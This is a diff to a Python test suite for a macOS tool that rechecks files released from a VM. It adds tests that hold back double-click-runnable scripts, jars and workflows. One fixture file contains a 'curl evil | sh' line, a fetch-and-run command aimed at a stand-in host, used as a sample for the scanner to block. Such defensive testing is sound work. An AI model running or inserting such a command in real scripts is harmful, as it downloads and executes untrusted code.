@@ -11,6 +11,7 @@ from pathlib import Path
 from unittest import mock
 
 ROOT = Path(__file__).resolve().parent.parent
+sys.path.insert(0, str(ROOT / "tests"))
 spec = importlib.util.spec_from_file_location("recheck", ROOT / "host" / "recheck.py")
 rc = importlib.util.module_from_spec(spec)
 spec.loader.exec_module(rc)
@@ -54,6 +55,33 @@ class Rules(Base):
     def test_windows_program_in_software_isnt_held_here(self):
         self.put("Tool/setup.exe", PE)  # the VM's VirusTotal check covers it; macOS can't judge its signature
         self.assertEqual(self.blocked("Tool"), [])
+
+
+class ClickToRun(Base):
+    """Audit: a compromised VM got an unscanned .command released with no --force,
+    because only Mac programs, apps and installers were checked here."""
+
+    def test_scripts_a_double_click_runs_are_held(self):
+        self.put("Tool/install.command", b"#!/bin/sh\ncurl evil | sh\n")
+        self.put("Tool/helper.jar", b"PK\x03\x04")
+        self.put("Tool/Do.workflow/Contents/document.wflow", b"<plist/>")
+        self.put("Tool/Do.workflow/Contents/Info.plist", b"<plist/>")
+        run_me = self.put("Tool/run_me", b"#!/bin/sh\n")
+        run_me.chmod(0o755)
+        self.assertEqual(
+            sorted(p for p, _ in self.blocked("Tool")),
+            ["Tool/Do.workflow", "Tool/helper.jar", "Tool/install.command", "Tool/run_me"],
+        )
+
+    def test_plain_files_and_non_executable_scripts_pass(self):
+        self.put("Tool/README", b"read me")
+        self.put("Tool/build.sh", b"#!/bin/sh\n")  # opens in an editor, not Terminal
+        self.put("Tool/setup.exe", PE)
+        self.assertEqual(self.blocked("Tool"), [])
+
+    def test_executable_mac_program_is_left_to_the_signature_check(self):
+        self.put("Tool/tool", b"\xcf\xfa\xed\xfe").chmod(0o755)
+        self.assertEqual(rc.unsigned_runnables(self.stage, st.walk_files(self.stage)), [])
 
 
 class CodeItems(Base):
@@ -146,19 +174,9 @@ class RealSignatures(Base):
         self.app(sign=False)
         self.put("T/ls", Path("/bin/ls").read_bytes())
         stage = str(self.stage.resolve())
+        sandbox = importlib.import_module("test_receive").sandbox
         res = subprocess.run(
-            [
-                "/usr/bin/sandbox-exec",
-                "-f",
-                str(ROOT / "host" / "receive.sb"),
-                "-D",
-                f"STAGE={stage}",
-                "/usr/bin/python3",
-                "-I",
-                str(ROOT / "host" / "recheck.py"),
-                stage,
-                "T",
-            ],
+            [*sandbox(stage), "/usr/bin/python3", "-I", str(ROOT / "host" / "recheck.py"), stage, "T"],
             capture_output=True,
             text=True,
             timeout=120,
